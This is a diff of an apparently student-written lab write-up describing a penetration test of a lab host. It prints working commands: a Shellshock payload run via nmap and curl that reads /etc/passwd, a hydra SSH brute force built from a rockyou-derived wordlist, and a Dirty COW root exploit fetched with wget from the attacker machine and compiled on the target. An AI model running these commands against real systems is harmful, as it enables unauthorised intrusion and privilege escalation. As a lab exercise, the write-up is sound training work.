@@ -22,8 +22,10 @@ My sources are below:
 
 
 ## Remote Code Execution
+### Nmap
 - One command that I used to remotely execute commands is nmap. I used this command: ```sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/uname -s -r -v" 10.0.5.23```
   - That command uses nmap arguments to remotely execute the ```uname``` command to retrieve the running kernel version.
+### Curl
 - One command that I used to remotely execute commands is curl. 
 - I used the command ```curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/passwd' bash -s :'' http://10.0.5.23/cgi-bin/status```
   - That command execute a chosen command, by exploiting the webserver. The command uses the ```cat``` command to output the contents of the /etc/passwd file
@@ -36,7 +38,8 @@ My sources are below:
 - I used the /usr/share/wordlists/rockyou.txt.gz file to help create a list of potential passwords for the samwise user.
 - I first extracted the rockyou.txt.gz file using ```sudo gzip -d /usr/share/wordlists/rockyou.txt.gz```
 - I then used the command ``` cat /usr/share/wordlists/rockyou.txt | grep -i "samwise" > passwordlist.txt``` to gather a list of possible passwords for the samwise user.
-- I then used the command ```hydra -l samwise -P passwordlist.txt 10.0.5.23 -t 4 ssh``` to determine the password for the samwise user, using passwordlist.txt
+### Brute Force Password Cracking
+- I used the command ```hydra -l samwise -P passwordlist.txt 10.0.5.23 -t 4 ssh``` to determine the password for the samwise user, using passwordlist.txt
 - Before testing out the ssh, I had to create and edit the ~/.ssh/config file by adding the lines:
 ```
 HostkeyAlgorithms +ssh-rsa
@@ -47,9 +50,11 @@ PubkeyAcceptedAlgorithms +ssh-rsa
 - I was then able to ssh into 10.0.5.23 using the samwise user and the password.
 
 ## Root Compromise
+### Using Searchsploit
 - I searched for known exploits on the Linux Kernel version of the target host using the command ```searchsploit Linux Kernel 2.6```. The command provided a list of known exploits for the linux kernel version.
  - I decided to use exploit 40839, which is a "dirty COW", race condition privilege escalation exploit. The exploit creates a user with root priviledges.
 - I used the command, ```searchsploit -m 40839``` to download the exploit code
+### Performing the Exploit
 - I invoked a webserver on my kali VM on port 8017 using ```python3 -m http.serer 8017``` 
 - I used ssh to access the target host using the samwise user. I then used the command, ```wget http://10.0.99.53/40839.c``` to retrieve the exploit from my Kali VM.
 - On the target host, I used the command, ```gcc 40839.c -o dirtycow -lpthread -lcrypt``` to create a program that runs the exploit.
